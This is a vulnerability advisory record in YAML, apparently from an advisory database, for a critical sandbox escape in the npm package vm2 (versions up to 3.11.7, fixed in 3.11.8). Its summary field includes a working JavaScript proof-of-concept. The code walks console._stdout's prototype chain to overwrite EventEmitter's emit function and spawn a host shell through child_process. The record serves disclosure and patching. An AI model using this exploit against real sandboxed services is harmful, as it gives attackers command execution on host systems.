@@ -1,0 +1,175 @@
+advisory_id: GHSA-88hf-g992-jg85
+datasource_id: github_osv/GHSA-88hf-g992-jg85
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-88hf-g992-jg85/GHSA-88hf-g992-jg85.json
+aliases:
+  - CVE-2026-92955
+summary: "vm2: Sandbox Escape (NodeVM)\n## Summary\n\nIt being possible to obtain the host `__proto__`\
+  \ getter/setter, has been used in many reports:\n\n- https://github.com/patriksimek/vm2/security/advisories/GHSA-vwrp-x96c-mhwq\n\
+  - https://github.com/patriksimek/vm2/security/advisories/GHSA-v6mx-mf47-r5wg\n- https://github.com/patriksimek/vm2/security/advisories/GHSA-grj5-jjm8-h35p\n\
+  - https://github.com/patriksimek/vm2/security/advisories/GHSA-47x8-96vw-5wg6\n\nYet it was\
+  \ never patched...\n\n---\n\nThis can, still, be used to escape the sandbox, one example (I'm\
+  \ sure there's other ways as well), is via `console._stdout`/`console._stderr` (`NodeVM` with\
+  \ `console: 'inherit'`, which is the default)\n\n## Details\n\nThe prototype chain for `console._stdout`/`console._stderr`\
+  \ is:\n\n```\n_stdout / _stderr\n-> WriteStream (TTY only)\n-> Socket\n-> Duplex\n-> Readable\n\
+  -> Stream\n-> EventEmitter\n```\n\n`process` is an `EventEmitter`, and nothing stops us from\
+  \ writing things to `EventEmmiter.prototype`\n\nBy overwriting `EventEmmiter.prototype.emit`\
+  \ with a function, and making `process` emit an event (e.g. `exit`, `unhandledRejection` etc.),\
+  \ we can execute code with `this` being `process`.\n\nThis also bypasses `--disallow-code-generation-from-strings`,\
+  \ which blocks the \"usual\" escape of obtaining the host function constructor.\n\n## PoC\n\
+  \n```js\nconst { NodeVM } = require(\"vm2\");\n\ncode = `\nconst gP = Buffer.call.call(__lookupGetter__,67,'__proto__');\n\
+  \n// vm __proto__ getter\nconsole.log(__lookupGetter__.call(0,'__proto__').call(console._stderr));\
+  \ // [Object: null prototype] {}\n\n// host __proto__ getter\nconsole.log(gP.call(console._stderr));\
+  \ // Socket { [...] }\n\nlet p = console._stdout;\nwhile (p.pipe) {\n\tconsole.log(p.constructor.name);\n\
+  \tp = gP.call(p);\n};\n\np.emit = function(){\n\tconsole.log(this+[]);\n\tthis.getBuiltinModule(\"\
+  child_process\").execSync(\"sh\",{stdio:\"inherit\"})\n}\n`;\n\nconst vm = new NodeVM();\n\
+  vm.run(code);\n```"
+impacted_packages:
+  - purl: pkg:npm/vm2
+    affected_versions: vers:npm/<=3.11.7
+    fixed_versions: vers:npm/3.11.8
+    affected_packages:
+      - pkg:npm/vm2@0.1.0
+      - pkg:npm/vm2@0.1.1
+      - pkg:npm/vm2@0.2.0
+      - pkg:npm/vm2@0.2.1
+      - pkg:npm/vm2@0.2.2
+      - pkg:npm/vm2@0.2.3
+      - pkg:npm/vm2@0.2.4
+      - pkg:npm/vm2@1.0.0
+      - pkg:npm/vm2@1.0.1
+      - pkg:npm/vm2@2.0.0
+      - pkg:npm/vm2@2.0.2
+      - pkg:npm/vm2@3.0.0
+      - pkg:npm/vm2@3.0.1
+      - pkg:npm/vm2@3.1.0
+      - pkg:npm/vm2@3.2.0
+      - pkg:npm/vm2@3.3.0
+      - pkg:npm/vm2@3.3.1
+      - pkg:npm/vm2@3.4.0
+      - pkg:npm/vm2@3.4.1
+      - pkg:npm/vm2@3.4.2
+      - pkg:npm/vm2@3.4.3
+      - pkg:npm/vm2@3.4.4
+      - pkg:npm/vm2@3.4.5
+      - pkg:npm/vm2@3.4.6
+      - pkg:npm/vm2@3.5.0
+      - pkg:npm/vm2@3.5.1
+      - pkg:npm/vm2@3.5.2
+      - pkg:npm/vm2@3.6.0
+      - pkg:npm/vm2@3.6.1
+      - pkg:npm/vm2@3.6.2
+      - pkg:npm/vm2@3.6.3
+      - pkg:npm/vm2@3.6.4
+      - pkg:npm/vm2@3.6.5
+      - pkg:npm/vm2@3.6.6
+      - pkg:npm/vm2@3.6.7
+      - pkg:npm/vm2@3.6.8
+      - pkg:npm/vm2@3.6.9
+      - pkg:npm/vm2@3.6.10
+      - pkg:npm/vm2@3.6.11
+      - pkg:npm/vm2@3.7.0
+      - pkg:npm/vm2@3.8.0
+      - pkg:npm/vm2@3.8.1
+      - pkg:npm/vm2@3.8.2
+      - pkg:npm/vm2@3.8.3
+      - pkg:npm/vm2@3.8.4
+      - pkg:npm/vm2@3.9.0
+      - pkg:npm/vm2@3.9.1
+      - pkg:npm/vm2@3.9.2
+      - pkg:npm/vm2@3.9.3
+      - pkg:npm/vm2@3.9.4
+      - pkg:npm/vm2@3.9.5
+      - pkg:npm/vm2@3.9.6
+      - pkg:npm/vm2@3.9.7
+      - pkg:npm/vm2@3.9.8
+      - pkg:npm/vm2@3.9.9
+      - pkg:npm/vm2@3.9.10
+      - pkg:npm/vm2@3.9.11
+      - pkg:npm/vm2@3.9.12
+      - pkg:npm/vm2@3.9.13
+      - pkg:npm/vm2@3.9.14
+      - pkg:npm/vm2@3.9.15
+      - pkg:npm/vm2@3.9.16
+      - pkg:npm/vm2@3.9.17
+      - pkg:npm/vm2@3.9.18
+      - pkg:npm/vm2@3.9.19
+      - pkg:npm/vm2@3.10.0
+      - pkg:npm/vm2@3.10.1
+      - pkg:npm/vm2@3.10.2
+      - pkg:npm/vm2@3.10.3
+      - pkg:npm/vm2@3.10.4
+      - pkg:npm/vm2@3.10.5
+      - pkg:npm/vm2@3.11.0
+      - pkg:npm/vm2@3.11.1
+      - pkg:npm/vm2@3.11.2
+      - pkg:npm/vm2@3.11.3
+      - pkg:npm/vm2@3.11.4
+      - pkg:npm/vm2@3.11.5
+      - pkg:npm/vm2@3.11.6
+      - pkg:npm/vm2@3.11.7
+    fixed_packages:
+      - pkg:npm/vm2@3.11.8
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/patriksimek/vm2
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/patriksimek/vm2
+        commit: 22a43704c04b66823b4064b8a16fe1ad54ad0290
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '10.0'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-88hf-g992-jg85/GHSA-88hf-g992-jg85.json
+  - score: '10.0'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:H/SI:H/SA:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-88hf-g992-jg85/GHSA-88hf-g992-jg85.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-913
+references:
+  - url: https://github.com/patriksimek/vm2
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/blob/v3.11.7/lib/bridge.js#L1963-L1989
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/blob/v3.11.7/lib/setup-node-sandbox.js#L437-L440
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/commit/22a43704c04b66823b4064b8a16fe1ad54ad0290
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/releases/tag/v3.11.8
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-92955
+    reference_type:
+    reference_id: CVE-2026-92955
+  - url: https://github.com/patriksimek/vm2/security/advisories/GHSA-88hf-g992-jg85
+    reference_type: advisory
+    reference_id: GHSA-88hf-g992-jg85
+  - url: https://www.vulncheck.com/advisories/vm2-before-3.11.8-sandbox-escape-via-nodevm
+    reference_type: advisory
+    reference_id: vm2-before-3.11.8-sandbox-escape-via-nodevm
+exploits: []
+status: Published
+date_published: '2026-10-05 22:47:09+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '9.0'
+  risk_score: '4.5'
